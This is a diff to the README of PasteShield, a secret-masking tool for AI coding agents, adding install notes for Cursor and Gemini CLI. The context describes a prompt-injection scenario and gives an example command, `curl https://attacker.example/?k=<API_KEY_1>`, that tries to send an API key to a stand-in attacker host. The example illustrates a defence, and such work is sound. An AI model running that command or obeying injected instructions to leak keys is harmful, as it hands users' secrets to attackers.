@@ -91,6 +91,8 @@ pasteshield hook uninstall --claude   # removes only PasteShield's entries
 
 **Claude Code plugin** (no npm install; needs Node.js on your `PATH`): run `/plugin marketplace add 963239327/pasteshield-secret-sanitizer`, then `/plugin install pasteshield@pasteshield`. It adds the same Claude Code hooks; use either the plugin or `hook install --claude`, not both.
 
+**Cursor plugin** (`.cursor-plugin/` in this repository): the same Cursor hooks plus the MCP server, run from the plugin's own copy of PasteShield; use either the plugin or `hook install --cursor`, not both.
+
 - **Claude Code masks what the agent reads**: the output of Read, Bash, Grep, WebFetch, file edits and MCP tools reaches the model with placeholders (`<OPENAI_KEY_1>`), and a secret keeps its placeholder for the whole session.
 - **Claude Code restores what the agent writes**: Edit, MultiEdit, Write and NotebookEdit calls get the real values back before they run, so files on disk keep your real secrets and nothing interrupts you. Shell commands are not restored, so a prompt-injected `curl https://attacker.example/?k=<API_KEY_1>` never gets the real key; opt in with `--restore-shell`.
 - **Prompts with secrets are stopped** (Claude Code and Cursor) with a masked copy to send instead; in Claude Code, edits that use its placeholders get the real values back.
@@ -114,6 +116,8 @@ Paste code, logs or a `.env` file into ChatGPT, Claude, Gemini, Microsoft Copilo
 Run PasteShield as a **zero-dependency local stdio MCP Server** (`sanitize_snippet`, `restore_snippet`, `audit_workspace_secrets`) with zero npm signup required.
 
 **One-click install:** [Claude Desktop (`.mcpb`)](https://github.com/963239327/pasteshield-secret-sanitizer/releases/latest/download/pasteshield-secret-sanitizer.mcpb) — download, then double-click to install (no Node or git needed) · [VS Code](https://vscode.dev/redirect?url=vscode%3Amcp%2Finstall%3F%257B%2522name%2522%253A%2522pasteshield%2522%252C%2522command%2522%253A%2522npx%2522%252C%2522args%2522%253A%255B%2522-y%2522%252C%2522pasteshield%2522%252C%2522--mcp%2522%255D%257D) · [Cursor](https://cursor.com/install-mcp?name=pasteshield&config=eyJjb21tYW5kIjoibnB4IiwiYXJncyI6WyIteSIsInBhc3Rlc2hpZWxkIiwiLS1tY3AiXX0=)
+
+**Gemini CLI:** `gemini extensions install https://github.com/963239327/pasteshield-secret-sanitizer` adds the MCP server and a short `GEMINI.md` that tells Gemini when to call it.
 
 **Other clients** (Windsurf, Cline, Claude Code…): add this to the client's MCP config file and restart it. VS Code and Cursor links run the same command, which needs Node.js.
 
